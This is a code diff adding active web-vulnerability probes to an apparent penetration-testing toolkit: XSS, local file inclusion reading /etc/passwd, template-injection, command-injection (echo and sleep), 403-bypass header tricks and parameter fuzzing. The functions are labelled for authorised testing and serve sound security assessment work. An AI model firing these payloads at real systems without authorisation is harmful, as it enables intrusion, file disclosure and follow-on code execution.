@@ -827,6 +827,223 @@ def connections(kind: str = "established") -> dict:
                note="established TCP only — UDP voice peers are not OS-tracked; use a packet capture to see those")
 
 
+# ===========================================================================
+# PACK 9 — More active web tests (panel-only, AUTHORISED USE ONLY)
+# ===========================================================================
+def xss_test(url: str, param: str, method: str = "GET") -> dict:
+    """Reflected-XSS probe: inject a unique marker with HTML metachars and see if it
+    comes back unencoded. Authorised targets only."""
+    if not url or not param:
+        return _err("url and param required")
+    token = "xss" + secrets.token_hex(3)
+    probes = ["<%s>" % token, '"><%s>' % token, "'><%s>" % token,
+              "<img src=x onerror=%s>" % token]
+    findings = []
+    try:
+        for p in probes:
+            _, text, _ = _http_send(method, url, {param: p}, 10)
+            if p in text:
+                findings.append({"payload": p, "signal": "reflected raw (unencoded) — likely XSS"})
+            elif token in text:
+                findings.append({"payload": p, "signal": "marker reflected but metachars encoded/stripped — check context"})
+        raw = any("raw" in f["signal"] for f in findings)
+        return _ok(url=url, param=param, findings=findings,
+                   verdict=("reflected XSS likely — verify in a browser" if raw
+                            else "marker reflected (encoded) — manual check" if findings
+                            else "no reflection detected"))
+    except Exception as e:
+        return _err(e)
+
+
+def lfi_test(url: str, param: str, method: str = "GET") -> dict:
+    """Local file inclusion / path traversal probe. Flags /etc/passwd, win.ini and
+    php://filter source leaks. Authorised targets only."""
+    if not url or not param:
+        return _err("url and param required")
+    payloads = ["../../../../../../etc/passwd", "....//....//....//....//etc/passwd",
+                "/etc/passwd", "..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
+                "../../../../../../windows/win.ini",
+                "php://filter/convert.base64-encode/resource=index.php"]
+    findings = []
+    try:
+        for p in payloads:
+            _, text, _ = _http_send(method, url, {param: p}, 10)
+            low = text.lower()
+            if re.search(r"root:.*?:0:0:", text):
+                findings.append({"payload": p, "signal": "/etc/passwd contents returned (LFI)"})
+            elif "[extensions]" in low or "for 16-bit app support" in low:
+                findings.append({"payload": p, "signal": "win.ini contents returned (LFI)"})
+            elif p.startswith("php://"):
+                m = re.search(r"[A-Za-z0-9+/]{60,}={0,2}", text)
+                if m:
+                    findings.append({"payload": p, "signal": "long base64 blob — possible source leak via php filter"})
+        return _ok(url=url, param=param, findings=findings,
+                   verdict="LFI/path-traversal likely" if findings else "no LFI signal")
+    except Exception as e:
+        return _err(e)
+
+
+def ssti_test(url: str, param: str, method: str = "GET") -> dict:
+    """Server-side template injection probe. Injects maths per engine and looks for the
+    evaluated result. Authorised targets only."""
+    if not url or not param:
+        return _err("url and param required")
+    marker = 1337 * 1337  # 1787569 — distinctive, unlikely by chance
+    payloads = {"{{1337*1337}}": "Jinja2/Twig", "${1337*1337}": "FreeMarker / JSP-EL",
+                "#{1337*1337}": "Ruby / Thymeleaf", "<%= 1337*1337 %>": "ERB (Ruby)",
+                "*{1337*1337}": "Thymeleaf", "{1337*1337}": "generic"}
+    findings = []
+    try:
+        for p, engine in payloads.items():
+            _, text, _ = _http_send(method, url, {param: p}, 10)
+            if str(marker) in text:
+                findings.append({"payload": p, "engine": engine, "signal": "evaluated to %d — SSTI" % marker})
+        return _ok(url=url, param=param, findings=findings,
+                   verdict="SSTI confirmed — try an RCE payload for that engine" if findings else "no template evaluation detected")
+    except Exception as e:
+        return _err(e)
+
+
+def cmdi_test(url: str, param: str, method: str = "GET") -> dict:
+    """Command-injection probe: output-based (echo a token) then time-based (sleep).
+    Authorised targets only."""
+    if not url or not param:
+        return _err("url and param required")
+    token = secrets.token_hex(4)
+    findings = []
+    try:
+        for p in ["; echo %s" % token, "| echo %s" % token, "& echo %s" % token,
+                  "`echo %s`" % token, "$(echo %s)" % token]:
+            _, text, _ = _http_send(method, url, {param: "1" + p}, 10)
+            if token in text:
+                findings.append({"payload": p, "type": "output-based", "signal": "echoed token reflected"})
+        for p in ["; sleep 5", "| sleep 5", "`sleep 5`", "& ping -c 5 127.0.0.1"]:
+            t0 = time.time()
+            _http_send(method, url, {param: "1" + p}, 15)
+            if time.time() - t0 > 4.5:
+                findings.append({"payload": p, "type": "time-based", "signal": "response delayed ~5s"})
+                break
+        return _ok(url=url, param=param, findings=findings,
+                   verdict="command injection likely" if findings else "no command-injection signal")
+    except Exception as e:
+        return _err(e)
+
+
+def bypass_403(url: str) -> dict:
+    """Try classic 403/401 access-control bypasses (path tricks + spoofed headers)
+    against a forbidden URL. Read-only GETs. Authorised targets only."""
+    if not url:
+        return _err("url required")
+    if not re.match(r"https?://", url):
+        url = "http://" + url
+    parsed = urllib.parse.urlparse(url)
+    base = "%s://%s" % (parsed.scheme, parsed.netloc)
+    path = parsed.path or "/"
+    try:
+        base_status, _, _ = _http_send("GET", url, None, 8)
+    except Exception as e:
+        return _err(e)
+    hits = []
+    variants = [path + "/", path + "//", path + "/.", path + "/..;/", "/%2e" + path,
+                "/./" + path.lstrip("/"), path + "..;/", path.upper(), path + "%20",
+                path + "%09", path + "?", path + "#", path + ".json", path + "/~"]
+    for v in variants:
+        try:
+            s, _, _ = _http_send("GET", base + v, None, 8)
+            if s < 400 and s != base_status:
+                hits.append({"method": "path", "variant": v, "status": s})
+        except Exception:
+            pass
+    header_tricks = [{"X-Original-URL": path}, {"X-Rewrite-URL": path},
+                     {"X-Forwarded-For": "127.0.0.1"}, {"X-Forwarded-Host": "127.0.0.1"},
+                     {"X-Custom-IP-Authorization": "127.0.0.1"}, {"X-Originating-IP": "127.0.0.1"},
+                     {"X-Remote-Addr": "127.0.0.1"}, {"Referer": base}]
+    for h in header_tricks:
+        try:
+            s, _, _ = _http_send("GET", url, None, 8, headers=h)
+            if s < 400 and s != base_status:
+                k, val = next(iter(h.items()))
+                hits.append({"method": "header", "variant": "%s: %s" % (k, val), "status": s})
+        except Exception:
+            pass
+    return _ok(url=url, baseline_status=base_status, bypasses=hits, found=bool(hits),
+               note="potential bypass(es) found — verify" if hits else "no bypass with these tricks")
+
+
+_PARAM_WORDS = (
+    "id page user username name q query search file path dir folder view show item cat category "
+    "lang language debug test admin action cmd command exec func callback redirect url uri next "
+    "return returnurl ret dest destination continue r u go out link site domain host ip port "
+    "key token api_key apikey access auth session sid uid gid pid order sort by filter type mode "
+    "format output template tpl include inc load data json xml ref referer source src img image "
+    "doc document report export import date from to start end limit offset count num number page_id "
+    "post_id product_id prod pid2 account email phone code pin otp hash sig signature val value"
+).split()
+
+
+def param_miner(url: str, method: str = "GET", wordlist_path: str = "") -> dict:
+    """Discover hidden GET/POST parameters a page quietly accepts (Arjun-lite): fuzz
+    param names and flag ones that reflect their value or change the response."""
+    if not url:
+        return _err("url required")
+    words = _load_wordlist(wordlist_path, _PARAM_WORDS, 5000)
+    rnd = "zz" + secrets.token_hex(4)
+    try:
+        _, base_text, _ = _http_send(method, url, {rnd: "1"}, 10)
+    except Exception as e:
+        return _err(e)
+    base_len = len(base_text)
+    hits = []
+
+    def check(w):
+        val = secrets.token_hex(3)
+        try:
+            _, text, _ = _http_send(method, url, {w: val}, 7)
+        except Exception:
+            return None
+        if val in text:
+            return {"param": w, "signal": "value reflected in response"}
+        if abs(len(text) - base_len) > max(48, base_len * 0.05):
+            return {"param": w, "signal": "response changed (len %d vs %d)" % (len(text), base_len)}
+        return None
+
+    with _cf.ThreadPoolExecutor(max_workers=20) as ex:
+        for r in ex.map(check, words):
+            if r:
+                hits.append(r)
+    return _ok(url=url, method=method.upper(), tested=len(words), found=hits, hit_count=len(hits))
+
+
+def csrf_check(url: str) -> dict:
+    """Pull a page's forms and flag missing anti-CSRF tokens + weak SameSite cookies."""
+    if not url:
+        return _err("url required")
+    try:
+        _, text, hdrs = _http_send("GET", url, None, 10)
+    except Exception as e:
+        return _err(e)
+    forms = []
+    for m in re.finditer(r"<form\b([^>]*)>(.*?)</form>", text, re.I | re.S):
+        attrs, body = m.group(1), m.group(2)
+        mm = re.search(r'method\s*=\s*["\']?(\w+)', attrs, re.I)
+        meth = mm.group(1).upper() if mm else "GET"
+        am = re.search(r'action\s*=\s*["\']([^"\']*)', attrs, re.I)
+        tokens = re.findall(
+            r'name\s*=\s*["\']([^"\']*(?:csrf|token|nonce|authenticity|xsrf)[^"\']*)["\']',
+            body, re.I)
+        forms.append({"method": meth, "action": (am.group(1) if am else "(self)"),
+                      "has_csrf_token": bool(tokens), "token_fields": tokens})
+    setc = hdrs.get("Set-Cookie", "") or hdrs.get("set-cookie", "")
+    samesite = "present" if "samesite" in setc.lower() else ("MISSING" if setc else "no cookies set")
+    issues = []
+    for f in forms:
+        if f["method"] == "POST" and not f["has_csrf_token"]:
+            issues.append("POST form to '%s' has no CSRF token" % f["action"])
+    if setc and samesite == "MISSING":
+        issues.append("cookie(s) set without SameSite")
+    return _ok(url=url, forms=forms, samesite=samesite, issues=issues or ["no obvious CSRF issues"])
+
+
 def extract_ips(text: str) -> dict:
     """Pull every IPv4, IPv6 and CIDR out of pasted text (nmap output, logs, a
     scope list). De-duplicated and validated."""
